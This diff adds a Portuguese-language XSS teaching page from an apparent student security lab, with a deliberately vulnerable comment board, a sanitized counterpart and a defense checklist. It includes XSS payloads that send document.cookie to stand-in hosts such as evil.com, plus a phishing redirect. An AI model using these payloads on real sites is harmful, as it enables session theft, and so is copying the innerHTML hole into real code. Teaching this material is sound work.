@@ -1,0 +1,231 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>XSS — SegLab</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Syne:wght@400;700;800&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="../css/shared.css">
+</head>
+<body>
+  <nav class="page-nav">
+    <a href="../index.html">← SegLab</a>
+    <span class="sep">/</span>
+    <span style="color: #f0a000">XSS</span>
+  </nav>
+
+  <div class="hero" style="margin: 20px;">
+    <h2>Igor Trindade Tomaz - RA: 761551</h2>
+  </div>
+
+  <div class="page-header">
+    <div class="vuln-badge" style="color: #f0a000; border-color: rgba(240,160,0,0.4)">02 — Script Injection</div>
+    <h1>Cross-Site Scripting (XSS)</h1>
+    <p>Quando a aplicação renderiza input do usuário como HTML sem sanitização, um atacante pode injetar código JavaScript que executa no navegador de outras vítimas — roubando cookies, tokens, ou redirecionando sessões.</p>
+  </div>
+
+  <div class="page-content">
+
+    <!-- TIPOS E CÓDIGO -->
+    <div class="panel-full">
+      <div class="panel-label attack" style="--accent2: #f0a000"><span class="dot" style="background:#f0a000"></span>Tipos de XSS e como funcionam</div>
+      <div style="display: grid; grid-template-columns: repeat(3, 1fr); gap: 2px; background: var(--border);">
+        <div style="background: var(--surface2); padding: 24px;">
+          <div style="font-family: var(--mono); font-size: 11px; color: #f0a000; margin-bottom: 10px; text-transform:uppercase; letter-spacing:2px">Reflected XSS</div>
+          <p>Payload está na URL. Quando a vítima clica no link malicioso, o script é refletido na resposta e executa. Comum em barras de busca.</p>
+          <div class="code-block" style="margin-top: 12px; font-size: 11px">
+<span class="c-muted"># URL maliciosa enviada à vítima:</span>
+/search?q=<span class="c-red">&lt;script&gt;
+  fetch('evil.com?c='+document.cookie)
+&lt;/script&gt;</span>
+          </div>
+        </div>
+        <div style="background: var(--surface2); padding: 24px;">
+          <div style="font-family: var(--mono); font-size: 11px; color: #f04060; margin-bottom: 10px; text-transform:uppercase; letter-spacing:2px">Stored XSS ⚠ Pior</div>
+          <p>Payload é salvo no banco (comentários, perfis). Todo usuário que visualiza a página executa o script. Afeta múltiplas vítimas.</p>
+          <div class="code-block" style="margin-top: 12px; font-size: 11px">
+<span class="c-muted"># Comentário salvo no banco:</span>
+<span class="c-red">"&lt;img src=x
+  onerror='stealCookies()'&gt;"</span>
+<span class="c-muted"># Executa para qualquer
+# visitante da página!</span>
+          </div>
+        </div>
+        <div style="background: var(--surface2); padding: 24px;">
+          <div style="font-family: var(--mono); font-size: 11px; color: #a060f0; margin-bottom: 10px; text-transform:uppercase; letter-spacing:2px">DOM-Based XSS</div>
+          <p>O JavaScript do frontend manipula o DOM com dados da URL sem sanitizar. O payload nunca chega ao servidor.</p>
+          <div class="code-block" style="margin-top: 12px; font-size: 11px">
+<span class="c-muted">// Código vulnerável:</span>
+<span class="c-red">div.innerHTML =
+  location.hash.slice(1);</span>
+<span class="c-muted">// URL: /page#&lt;img onerror=...&gt;</span>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- DEMO VULNERÁVEL -->
+    <div class="panel">
+      <div class="panel-label attack" style="color:#f0a000"><span class="dot" style="background:#f0a000"></span>Demo — Mural Vulnerável</div>
+      <p>Este mural renderiza o HTML diretamente. Tente inserir um payload XSS.</p>
+
+      <div class="lab-form" style="margin-top: 16px;">
+        <div class="field-group">
+          <label>Seu comentário</label>
+          <input id="xss-input" class="lab-input"
+            value='<img src=x onerror="this.parentNode.innerHTML=&apos;<div style=background:red;padding:20px;color:white;font-weight:bold>⚠ XSS EXECUTADO! Cookie: FAKE_SESSION_ID_abc123&lt;/div&gt;&apos;">'
+            placeholder="Digite um comentário...">
+        </div>
+        <div style="display: flex; gap: 10px; flex-wrap: wrap;">
+          <button class="btn btn-attack" onclick="postVulnComment()">▶ Postar (Vulnerável)</button>
+          <button class="btn btn-warn" onclick="fillXSSPayload('cookie')">payload: roubar cookie</button>
+          <button class="btn btn-warn" onclick="fillXSSPayload('redirect')">payload: redirect</button>
+        </div>
+      </div>
+
+      <div style="margin-top: 20px;">
+        <div style="font-family: var(--mono); font-size: 11px; color: var(--muted); margin-bottom: 8px; text-transform:uppercase; letter-spacing:1px">Mural (renderiza HTML bruto):</div>
+        <div id="vuln-board" style="background: var(--bg); border: 1px solid var(--border); padding: 20px; min-height: 80px; border-radius: 2px;">
+          <span style="color: var(--muted); font-family: var(--mono); font-size: 12px">// Comentários aparecerão aqui</span>
+        </div>
+      </div>
+    </div>
+
+    <!-- DEMO SEGURO -->
+    <div class="panel">
+      <div class="panel-label defense"><span class="dot"></span>Demo — Mural Protegido</div>
+      <p>Aqui o input é sanitizado antes de renderizar. O payload não executa.</p>
+
+      <div class="lab-form" style="margin-top: 16px;">
+        <div class="field-group">
+          <label>Seu comentário</label>
+          <input id="xss-safe-input" class="lab-input"
+            value='<script>alert("XSS")</script>'
+            placeholder="Tente injetar código...">
+        </div>
+        <button class="btn btn-defense" onclick="postSafeComment()">▶ Postar (Protegido)</button>
+      </div>
+
+      <div style="margin-top: 20px;">
+        <div style="font-family: var(--mono); font-size: 11px; color: var(--muted); margin-bottom: 8px; text-transform:uppercase; letter-spacing:1px">Mural (usa textContent):</div>
+        <div id="safe-board" style="background: var(--bg); border: 1px solid rgba(0,240,160,0.2); padding: 20px; min-height: 80px; border-radius: 2px;">
+          <span style="color: var(--muted); font-family: var(--mono); font-size: 12px">// Comentários protegidos aparecerão aqui</span>
+        </div>
+      </div>
+
+      <h3 style="margin-top: 24px">A diferença no código</h3>
+      <div class="code-block">
+<span class="c-muted"># ❌ VULNERÁVEL:</span>
+div.innerHTML = userInput
+
+<span class="c-muted"># ✅ SEGURO (textContent):</span>
+div.textContent = userInput
+
+<span class="c-muted"># ✅ SEGURO (DOMPurify lib):</span>
+<span class="c-yellow">import</span> DOMPurify <span class="c-yellow">from</span> <span class="c-green">'dompurify'</span>
+div.innerHTML = DOMPurify.sanitize(input)
+
+<span class="c-muted"># ✅ SEGURO (Flask/Jinja2 — auto-escape):</span>
+<span class="c-muted">{# Isso é seguro por padrão: #}</span>
+<span class="c-green">{{ user_comment }}</span>
+<span class="c-muted">{# Isso é PERIGOSO: #}</span>
+<span class="c-red">{{ user_comment | safe }}</span>
+      </div>
+    </div>
+
+    <!-- IMPACTO E DEFESA -->
+    <div class="panel-full">
+      <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 40px;">
+        <div>
+          <div class="panel-label attack" style="color: #f0a000"><span class="dot" style="background:#f0a000"></span>Impacto potencial</div>
+          <table class="impact-table">
+            <tr><th>Ataque</th><th>Severidade</th><th>Descrição</th></tr>
+            <tr><td>Session Hijacking</td><td><span class="badge badge-crit">Crítico</span></td><td>Roubo de cookies de sessão</td></tr>
+            <tr><td>Credential Theft</td><td><span class="badge badge-crit">Crítico</span></td><td>Fake login form injetado</td></tr>
+            <tr><td>Keylogging</td><td><span class="badge badge-high">Alto</span></td><td>Captura de teclado via JS</td></tr>
+            <tr><td>Defacement</td><td><span class="badge badge-med">Médio</span></td><td>Modificação visual da página</td></tr>
+            <tr><td>Redirecionamento</td><td><span class="badge badge-med">Médio</span></td><td>Redirecionar para site falso</td></tr>
+          </table>
+        </div>
+        <div>
+          <div class="panel-label defense"><span class="dot"></span>Checklist de defesa</div>
+          <ul class="step-list">
+            <li><span class="step-num">✓</span><div>Usar <strong>textContent</strong> em vez de <code>innerHTML</code> ao inserir dados do usuário</div></li>
+            <li><span class="step-num">✓</span><div>Usar biblioteca de sanitização como <strong>DOMPurify</strong></div></li>
+            <li><span class="step-num">✓</span><div>No backend: auto-escaping do template engine (Jinja2, Handlebars)</div></li>
+            <li><span class="step-num">✓</span><div>Definir <strong>Content-Security-Policy (CSP)</strong> no header HTTP</div></li>
+            <li><span class="step-num">✓</span><div>Marcar cookies como <strong>HttpOnly</strong> — JS não consegue lê-los</div></li>
+            <li><span class="step-num">✓</span><div>Validar e rejeitar inputs com tags HTML quando não são esperadas</div></li>
+          </ul>
+        </div>
+      </div>
+    </div>
+
+  </div>
+
+  <script>
+    function escapeHTML(str) {
+      return str
+        .replace(/&/g, '&amp;')
+        .replace(/</g, '&lt;')
+        .replace(/>/g, '&gt;')
+        .replace(/"/g, '&quot;')
+        .replace(/'/g, '&#39;');
+    }
+
+    const vulnComments = [];
+    const safeComments = [];
+
+    function postVulnComment() {
+      const input = document.getElementById('xss-input').value;
+      vulnComments.push(input);
+      const board = document.getElementById('vuln-board');
+      board.innerHTML = vulnComments.map((c, i) =>
+        `<div style="padding: 10px 0; border-bottom: 1px solid var(--border); font-size: 13px;">
+          <span style="font-family: var(--mono); font-size: 11px; color: var(--muted)">user_${i+1} // </span>
+          ${c}
+        </div>`
+      ).join('');
+    }
+
+    function postSafeComment() {
+      const input = document.getElementById('xss-safe-input').value;
+      safeComments.push(input);
+      const board = document.getElementById('safe-board');
+      board.innerHTML = '';
+
+      safeComments.forEach((c, i) => {
+        const wrapper = document.createElement('div');
+        wrapper.style.cssText = 'padding: 10px 0; border-bottom: 1px solid var(--border); font-size: 13px;';
+
+        const label = document.createElement('span');
+        label.style.cssText = 'font-family: var(--mono); font-size: 11px; color: var(--muted)';
+        label.textContent = `user_${i+1} // `;
+
+        const content = document.createElement('span');
+        content.textContent = c; // textContent — safe!
+
+        wrapper.appendChild(label);
+        wrapper.appendChild(content);
+
+        const note = document.createElement('div');
+        note.style.cssText = 'font-family: var(--mono); font-size: 11px; color: #00f0a0; margin-top: 6px';
+        note.textContent = `→ Renderizado como: "${escapeHTML(c)}"`;
+        wrapper.appendChild(note);
+
+        board.appendChild(wrapper);
+      });
+    }
+
+    function fillXSSPayload(type) {
+      const input = document.getElementById('xss-input');
+      if (type === 'cookie') {
+        input.value = `<script>document.write('<img src="https://evil.com/steal?cookie='+document.cookie+'">')<\/script>`;
+      } else if (type === 'redirect') {
+        input.value = `<script>window.location='https://evil-phishing-site.com'<\/script>`;
+      }
+    }
+  </script>
+</body>
+</html>
